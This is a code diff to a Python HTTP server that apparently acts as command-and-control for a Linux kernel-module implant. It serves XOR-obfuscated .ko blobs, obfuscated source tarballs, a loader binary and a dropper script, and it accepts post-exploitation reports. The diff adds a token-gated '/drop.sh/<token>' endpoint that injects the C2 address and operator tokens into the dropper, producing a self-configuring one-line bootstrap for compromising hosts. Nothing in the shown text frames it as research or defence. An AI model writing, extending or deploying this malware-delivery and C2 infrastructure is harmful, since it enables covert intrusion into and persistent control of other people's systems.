@@ -4,6 +4,7 @@
 Endpoints:
   POST /hello      — client info -> strategy (compile-service | cached-blob | build-then-upload)
   GET  /blob/<k>   — XOR'd ko blob (16B key || payload) for kernel k (cache hit)
+  GET  /drop.sh/<token> — self-configuring one-line client bootstrap
   POST /src        — obfuscated source tarball request (per-request random seed)
   POST /cache/<k>  — client uploads built .ko -> server XORs + caches it
   POST /report     — post-exploitation health report
@@ -21,6 +22,7 @@ import os
 import random
 import re
 import secrets
+import shlex
 import string
 import subprocess
 import sys
@@ -38,6 +40,8 @@ OBFUSCATOR = os.path.join(SRC_REPO, "obfuscator", "name_randomizer.py")
 OPSLOG = os.path.join(ROOT, "ops.log")
 WEBHOOK = os.environ.get("WEBHOOK_URL", "")
 CS_URL = os.environ.get("CS_URL", "").rstrip("/")
+CS_TOKEN = os.environ.get("CS_TOKEN", TOKEN)
+PUBLIC_URL = os.environ.get("PUBLIC_URL", "").rstrip("/")
 
 os.makedirs(CACHE, exist_ok=True)
 
@@ -162,6 +166,40 @@ class Handler(BaseHTTPRequestHandler):
     def log_message(self, *a):  # quiet
         pass
 
+    def _public_base(self):
+        if PUBLIC_URL:
+            return PUBLIC_URL
+        host = (self.headers.get("Host") or "").strip()
+        if not host or any(c.isspace() for c in host):
+            host = "127.0.0.1:%d" % PORT
+        proto = (self.headers.get("X-Forwarded-Proto") or "http")
+        proto = proto.split(",", 1)[0].strip()
+        if proto not in ("http", "https"):
+            proto = "http"
+        return "%s://%s" % (proto, host)
+
+    def _serve_drop_script(self, embed=False):
+        p = os.path.join(os.path.dirname(ROOT), "dropper", "drop.sh")
+        if not os.path.exists(p):
+            return self._send(404, {"err": "dropper not found"})
+        with open(p, "rb") as f:
+            data = f.read()
+        if embed:
+            prefix = (
+                "C2=%s\nTOKEN=%s\nCS_TOKEN=%s\nCS_URL=%s\n" % (
+                    shlex.quote(self._public_base()),
+                    shlex.quote(TOKEN),
+                    shlex.quote(CS_TOKEN),
+                    shlex.quote(CS_URL),
+                )
+            ).encode()
+            lines = data.splitlines(keepends=True)
+            if lines and lines[0].startswith(b"#!"):
+                data = lines[0] + prefix + b"".join(lines[1:])
+            else:
+                data = prefix + data
+        return self._send(200, data, ctype="text/plain")
+
     def do_POST(self):
         if not self._auth():
             return self._send(403, {"err": "bad token"})
@@ -275,10 +313,16 @@ class Handler(BaseHTTPRequestHandler):
         return self._send(404, {"err": "nope"})
 
     def do_GET(self):
+        path = self.path.split("?", 1)[0]
+        if path.startswith("/drop.sh/"):
+            tok = path[len("/drop.sh/"):]
+            if not TOKEN or not hmac.compare_digest(tok, TOKEN):
+                return self._send(403, {"err": "bad token"})
+            return self._serve_drop_script(embed=True)
         if not self._auth():
             return self._send(403, {"err": "bad token"})
-        if self.path.startswith("/blob/"):
-            kver = self.path.split("/", 2)[2]
+        if path.startswith("/blob/"):
+            kver = path.split("/", 2)[2]
             try:
                 cd = cache_dir(kver)
             except ValueError:
@@ -307,23 +351,19 @@ class Handler(BaseHTTPRequestHandler):
                 return self._send(200, proc.stdout, ctype="application/octet-stream")
             except Exception as e:
                 return self._send(500, {"err": str(e)})
-        if self.path == "/src":
+        if path == "/src":
             seed = random.randint(10**6, 10**9)
             tar = make_source_tar(seed)
             log_op("src-request", {"seed": seed, "bytes": len(tar)})
             return self._send(200, tar, ctype="application/gzip")
-        if self.path == "/loader.bin":
+        if path == "/loader.bin":
             p = os.path.join(os.path.dirname(ROOT), "dist", "loader")
             if not os.path.exists(p):
                 return self._send(404, {"err": "loader not built"})
             with open(p, "rb") as f:
                 return self._send(200, f.read(), ctype="application/octet-stream")
-        if self.path == "/drop.sh":
-            p = os.path.join(os.path.dirname(ROOT), "dropper", "drop.sh")
-            if not os.path.exists(p):
-                return self._send(404, {"err": "dropper not found"})
-            with open(p, "rb") as f:
-                return self._send(200, f.read(), ctype="text/plain")
+        if path == "/drop.sh":
+            return self._serve_drop_script(embed=False)
         return self._send(404, {"err": "nope"})
 
 
